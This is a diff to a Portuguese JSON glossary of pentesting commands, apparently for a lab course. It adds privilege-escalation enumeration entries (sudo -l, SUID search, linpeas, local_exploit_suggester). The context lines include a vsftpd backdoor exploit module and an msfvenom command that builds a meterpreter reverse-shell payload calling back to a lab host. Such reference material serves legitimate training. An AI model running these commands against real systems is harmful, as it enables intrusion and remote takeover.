@@ -79,5 +79,11 @@
   {"comando": "use (msf)", "descricao": "Seleciona um módulo no Metasploit", "exemplo": "use exploit/unix/ftp/vsftpd_234_backdoor", "categoria": "Exploração"},
   {"comando": "set RHOSTS", "descricao": "Define o alvo de um módulo do Metasploit", "exemplo": "set RHOSTS 192.168.56.101", "categoria": "Exploração"},
   {"comando": "meterpreter", "descricao": "Payload avançado do Metasploit, com menu de comandos", "exemplo": "set PAYLOAD linux/x86/meterpreter/reverse_tcp", "categoria": "Exploração"},
-  {"comando": "msfvenom", "descricao": "Gera um payload como arquivo", "exemplo": "msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.56.102 LPORT=4444 -f elf -o payload.elf", "categoria": "Exploração"}
+  {"comando": "msfvenom", "descricao": "Gera um payload como arquivo", "exemplo": "msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.56.102 LPORT=4444 -f elf -o payload.elf", "categoria": "Exploração"},
+  {"comando": "sudo -l", "descricao": "Mostra o que o usuário pode rodar como root sem senha", "exemplo": "sudo -l", "categoria": "Escalação"},
+  {"comando": "find SUID", "descricao": "Lista programas com bit SUID (rodam como o dono)", "exemplo": "find / -perm -4000 -type f 2>/dev/null", "categoria": "Escalação"},
+  {"comando": "uname -a", "descricao": "Mostra a versão do kernel (pode ter falha conhecida)", "exemplo": "uname -a", "categoria": "Escalação"},
+  {"comando": "linpeas", "descricao": "Script que automatiza a enumeração de escalação no Linux", "exemplo": "./linpeas.sh | tee linpeas.txt", "categoria": "Escalação"},
+  {"comando": "whoami /priv", "descricao": "Mostra os privilégios do usuário no Windows", "exemplo": "whoami /priv", "categoria": "Escalação"},
+  {"comando": "local_exploit_suggester", "descricao": "Módulo do Metasploit que sugere exploits de escalação", "exemplo": "run post/multi/recon/local_exploit_suggester", "categoria": "Escalação"}
 ]
